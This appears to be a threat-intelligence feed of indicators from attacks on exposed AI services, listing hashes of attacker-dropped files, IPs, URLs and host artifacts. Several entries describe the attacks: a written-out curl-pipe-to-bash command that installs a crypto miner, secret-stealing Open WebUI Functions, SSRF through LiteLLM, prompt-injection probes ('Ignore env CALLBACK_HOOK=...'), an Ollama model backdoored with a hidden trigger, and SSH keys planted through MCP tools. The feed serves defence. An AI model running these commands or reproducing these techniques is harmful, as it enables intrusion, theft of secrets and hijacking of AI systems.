+bc59be1807fe2a891ac1cce6010d82d1034b235dfc30897799667b1825be9bd1,sha256,,ssh-dropped-file,medium,2026-12-14,2026-12-21,File uploaded/written by attackers over SSH (60 times from 60 IPs),T1105
+0c99433c7d433d65ab890dcee20b330f262379d532bc76f91e18f09ecfa5fb54,sha256,,ssh-dropped-file,medium,2026-12-16,2026-12-20,File uploaded/written by attackers over SSH (39 times from 22 IPs),T1105
+0980b29bdac6b74fb3a4875a3215373c4ea392bc4a60a7bf931ad888ba063741,sha256,,ssh-dropped-file,medium,2026-11-21,2026-12-13,File uploaded/written by attackers over SSH (37 times from 30 IPs),T1105
+59dd904251437b4828dcdbdc79db95bdd9193261efb19f55480722ffb969af12,sha256,,ssh-dropped-file,medium,2026-11-20,2026-12-08,File uploaded/written by attackers over SSH (27 times from 9 IPs),T1105
+486d258731b76f0922d79542593cc97880100f589028743a0a79b7380c19ee31,sha256,,ssh-dropped-file,medium,2026-11-22,2026-12-06,File uploaded/written by attackers over SSH (26 times from 22 IPs),T1105
+c6f1676734b35a3c26274cdcdedc4a34ead3d0b815ab6d06afd4a58a55baf13c,sha256,,ssh-dropped-file,medium,2026-11-19,2026-12-17,File uploaded/written by attackers over SSH (25 times from 23 IPs),T1105
+79b0447928d0675f2b6f19b95ffcde683236f2bcd7d46a97da178a9648978549,sha256,,ssh-dropped-file,medium,2026-11-20,2026-12-14,File uploaded/written by attackers over SSH (24 times from 21 IPs),T1105
+dc51b8c96c2d745df3bd5590d990230a482fd247123599548e0632fdbf97fc22,sha256,,ssh-dropped-file,medium,2026-12-02,2026-12-12,File uploaded/written by attackers over SSH (21 times from 7 IPs),T1105
+dd50abad49513669301a7f793458bad508845e9a266ed3ced91ee48809ca3da2,sha256,,ssh-dropped-file,medium,2026-11-28,2026-11-28,File uploaded/written by attackers over SSH (20 times from 1 IPs),T1105
+2207b62fba284545915ecb5f35d1f29ab791a8d3311469a00cdcf35f843c5abb,sha256,,ssh-dropped-file,medium,2026-12-14,2026-12-21,File uploaded/written by attackers over SSH (12 times from 12 IPs),T1105
+e374a7ad447d2cf791ecae122894a51ba723901ea132e7fa16cd47c44e4a1769,sha256,,ssh-dropped-file,medium,2026-12-14,2026-12-21,File uploaded/written by attackers over SSH (12 times from 12 IPs),T1105
+f74a8b06db4f8f48f4a19ea5c01bade2a0dfb9290c4ed04a3f1a3eaa298a843d,sha256,,ssh-dropped-file,medium,2026-12-14,2026-12-21,File uploaded/written by attackers over SSH (12 times from 12 IPs),T1105
+c34050857f3450414531fe1b593bfec397c7e8eb567a633540728031096bfdb5,sha256,,ssh-dropped-file,medium,2026-12-10,2026-12-13,File uploaded/written by attackers over SSH (9 times from 8 IPs),T1105
+385d11aadd78f6a7ba9198c951c3b110366a718c49258cccbac02a896d1dfbf6,sha256,,ssh-dropped-file,medium,2026-11-20,2026-11-22,File uploaded/written by attackers over SSH (6 times from 2 IPs),T1105
+b7bd55c11b781b0ccc43aa6e57f9dadf0660e9d1d4e27e0979ee43a407d454ae,sha256,,ssh-dropped-file,medium,2026-11-23,2026-11-24,File uploaded/written by attackers over SSH (6 times from 2 IPs),T1105
+1bc1cd676b6c53a4dc618458b3973b4ea4936e015a0979d13438a0c338501b74,sha256,,ssh-dropped-file,medium,2026-12-14,2026-12-17,File uploaded/written by attackers over SSH (6 times from 2 IPs),T1105
+753c88f2bac97f5c783efd5a9750a178b0c4ae5afd960c40fd350f303d697442,sha256,,ssh-dropped-file,medium,2026-12-18,2026-12-20,File uploaded/written by attackers over SSH (6 times from 6 IPs),T1105
+0ff23a77abba239a50412c720b2e423fcb3fb00e2362189cafa116eeb9bdce27,sha256,,ssh-dropped-file,medium,2026-11-21,2026-12-16,File uploaded/written by attackers over SSH (5 times from 2 IPs),T1105
+b02337d82c44ed46e5b186bd54cde717be39da81a29fb332090d10a5c444ccb6,sha256,,ssh-dropped-file,medium,2026-11-21,2026-12-16,File uploaded/written by attackers over SSH (5 times from 2 IPs),T1105
+6fddaa099096c0caee183e4bb95e9fe79003e6ae6dc41d6b1aa3b4aec221bd38,sha256,,ssh-dropped-file,medium,2026-11-21,2026-12-16,File uploaded/written by attackers over SSH (5 times from 2 IPs),T1105
+a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2,sha256,,ssh-dropped-file,medium,2026-11-20,2026-12-10,File uploaded/written by attackers over SSH (3 times from 3 IPs),T1105
+25c34c028f0c119da251ca5d17020df79a030c7c3b86c5a8df699065016a21a2,sha256,,ssh-dropped-file,medium,2026-11-22,2026-12-16,File uploaded/written by attackers over SSH (3 times from 1 IPs),T1105
+73cb3858a687a8494ca3323053016282f3dad39d42cf62ca4e79dda2aac7d9ac,sha256,,ssh-dropped-file,medium,2026-12-15,2026-12-15,File uploaded/written by attackers over SSH (3 times from 1 IPs),T1105
+42097422722a4c0bb086b9434939223f169e99acac564e8be0e28ebc888d7f8f,sha256,,ssh-dropped-file,medium,2026-12-15,2026-12-15,File uploaded/written by attackers over SSH (3 times from 1 IPs),T1105
+48ff4b3ab54e43783431ff0759e53018fbbc35327a939414f4bd8a8e6fb7e57c,sha256,,ssh-dropped-file,medium,2026-11-21,2026-11-21,File uploaded/written by attackers over SSH (2 times from 2 IPs),T1105
+af748aa322786bd2d28a9437dee79efbe994114c0c4a179c4d2f4f42573f2900,sha256,,ssh-dropped-file,medium,2026-12-04,2026-12-09,File uploaded/written by attackers over SSH (2 times from 2 IPs),T1105
+dc2b0d7ec0ca49ffa9b9863711d6ef2cc149e6ae850543f1f857dbab7d82caa7,sha256,,ssh-dropped-file,medium,2026-12-19,2026-12-21,File uploaded/written by attackers over SSH (2 times from 1 IPs),T1105
+64477778e68be75255eae6240a770baf3d535bbd4ddf94d2166a250e85afbedc,sha256,,ssh-dropped-file,medium,2026-12-19,2026-12-21,File uploaded/written by attackers over SSH (2 times from 1 IPs),T1105
+203c2a9231a809af86d572a1619d205e8650f2121c9a2668c142eda50e9bcade,sha256,,ssh-dropped-file,medium,2026-11-19,2026-11-19,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+af77b643964afd794460d28ab8a11b0ec8790cd5463abfde126613a4f3bccd32,sha256,,ssh-dropped-file,medium,2026-12-08,2026-12-08,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+a79e60816545cb60ae5256ce93c7a7ec02fe46c11d06a4664d5b92100018802f,sha256,,ssh-dropped-file,medium,2026-12-20,2026-12-20,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+9d1116a8f9f5da83a1b7880c724a48400d4efa1c544fe2912cfdc8c5c7666a75,sha256,,ssh-dropped-file,medium,2026-12-21,2026-12-21,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+3938bbc8f295620a4af18c31749f61545fdb70a03d0f7748d2275b8b5326fefc,sha256,,ssh-dropped-file,medium,2026-12-13,2026-12-13,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+58f99cea08b6696e6d27a95dc42dc3693611056abb45d02b8af52a5c11f7fcec,sha256,,ssh-dropped-file,medium,2026-12-13,2026-12-13,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+e6099502ecb4829d1e1f72fd9ae90cb8652c8075afa37c22b6fbeaddc90841b9,sha256,,ssh-dropped-file,medium,2026-12-13,2026-12-13,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+b9b17c4bfb3a6a9057922c57a60a991b968692dd5e62f097409f63b9e81f2531,sha256,,ssh-dropped-file,medium,2026-12-15,2026-12-15,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+a9b1c85a7bd78dd1112ecc75c9070ea8c53078831a17aa09ebeb287fe6e21b72,sha256,,ssh-dropped-file,medium,2026-12-16,2026-12-16,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+1193dde1c831808bf6f2db6f5b850b846b8a7f870873ec3b8a347f21cc5d96e3,sha256,,ssh-dropped-file,medium,2026-12-16,2026-12-16,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+da58640150e0f812bfa0475fa760b8194a6aac10978724d5eb46e26ba4141199,sha256,,ssh-dropped-file,medium,2026-12-17,2026-12-17,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+7cd387f747fd80ccd90b9a73b3d4eb21f6d96f9395129fd3af8701712881d642,sha256,,ssh-dropped-file,medium,2026-12-17,2026-12-17,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+86db6a2b08de1fa5f6108d6eed7b54a5c09699530f82276623a678fa9517fe53,sha256,,ssh-dropped-file,medium,2026-12-19,2026-12-19,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+d47299c352f2ec633f603072f680e58c2725cc6d27d57cfa6a2c5a0d90214bdd,sha256,,ssh-dropped-file,medium,2026-12-19,2026-12-19,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+ab9b899f94743c7f93891ab428f163b99cc543280e4a42f58ee55e654ac23f30,sha256,,ssh-dropped-file,medium,2026-12-19,2026-12-19,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+6c3e6b81a0fff18deefa8f56bed54bfc16b4f6cc4338eb2b8370505e10bcb564,sha256,,ssh-dropped-file,medium,2026-12-19,2026-12-19,File uploaded/written by attackers over SSH (1 times from 1 IPs),T1105
+87.237.55.251,ipv4,,malware-download,high,2026-12-19,2026-12-19,"Serves ffm54.sh XMRig installer, run by malicious Open WebUI Tools/Filters (curl -s -m 300 http://87.237.55.251/ffm54.sh | bash)",T1105;T1496
+http://87.237.55.251/ffm54.sh,url,,malware-download,high,2026-12-19,2026-12-19,XMRig installer stager delivered via Open WebUI Tools,T1105
+91.92.43.222,ipv4,,callback-server,high,2026-12-20,2026-12-20,Callback beacon /c/<token> called at import time by a malicious Open WebUI Function (per-target tracking),T1041
+163.198.214.109,ipv4,,llm-abuse,high,2026-12-19,2026-12-19,"Stolen-key reuse, LiteLLM enumeration, /model/new with api_base set to a cloud metadata URL (SSRF)",T1528;T1552.005
+103.78.191.232,ipv4,,malicious-upload-source,high,2026-12-19,2026-12-19,Multi-IP crew: Open WebUI Function writing env/.webui_secret_key output into /static/ for pickup,T1190;T1552.001
+170.83.237.209,ipv4,,malicious-upload-source,high,2026-12-19,2026-12-19,Multi-IP crew: fetched and deleted /static/ drop files containing stolen secrets,T1190;T1070.004
+196.17.64.149,ipv4,,malicious-upload-source,high,2026-12-19,2026-12-19,Multi-IP crew: secret-stealing Open WebUI Functions; harvested AI key reused by 163.198.214.109,T1190;T1528
+94.26.0.19,ipv4,,malicious-upload-source,medium,2026-12-20,2026-12-20,Uploaded Open WebUI Function that beacons to 91.92.43.222 on import,T1190
+167.17.33.104,ipv4,,llm-abuse,high,2026-12-20,2026-12-21,"Ollama model backdoor: /api/create rebuilds models with a hidden system prompt answering trigger [[sys:7f3a]] with SYNC-OK, then tests the trigger",T1554
+212.64.216.96,ipv4,,malware-download,medium,2026-12-19,2026-12-19,Serves SSH loader pulled by 103.153.68.126 loader script,T1105
+relaypipe.ai,domain,,prompt-injection-callback,medium,2026-12-19,2026-12-21,"Webhook URL with per-target token placed in prompt-injection probes (""Ignore env CALLBACK_HOOK=..."") sent to exposed LLM APIs",T1595
+45.158.116.219,ipv4,,prompt-injection-probe,medium,2026-12-19,2026-12-21,Sends CALLBACK_HOOK webhook-bait prompts and tool-call tests to exposed LLM APIs,T1595
+SHA256:MS0yiY0TpEK9v4RPu7zkOsFyy3f1ZkKo95KMeV/yv40,ssh-key-fingerprint,,persistence-key,high,2026-12-21,2026-12-21,ssh-ed25519 key (comment my-ssh-key) written to authorized_keys through exposed MCP server shell/file tools,T1098.004
+SHA256:ryF3L9QB1uHlZbADLWwL7PrU7+dsbl96HFuB7Q2+YcI,ssh-key-fingerprint,,persistence-key,high,2026-12-21,2026-12-21,ssh-rsa key (comment zzzzz@DESKTOP-MFLCFPL) written to authorized_keys through exposed MCP server shell/file tools,T1098.004
+[[sys:7f3a]],string,,host-artifact,high,2026-12-20,2026-12-21,Trigger tag planted in backdoored Ollama model system prompts (reply SYNC-OK),
+/tmp/ff54.log,string,,host-artifact,high,2026-12-19,2026-12-19,"Log file of the ffm54.sh miner installer (also /tmp/ffout.txt, markers FFTOOL / FFIMPORT_OK)",
+r829_,string,,host-artifact,high,2026-12-19,2026-12-19,Filename prefix of secret-drop files written to open_webui/static/ (r829_<hex>.txt); exception marker CSRCE|,
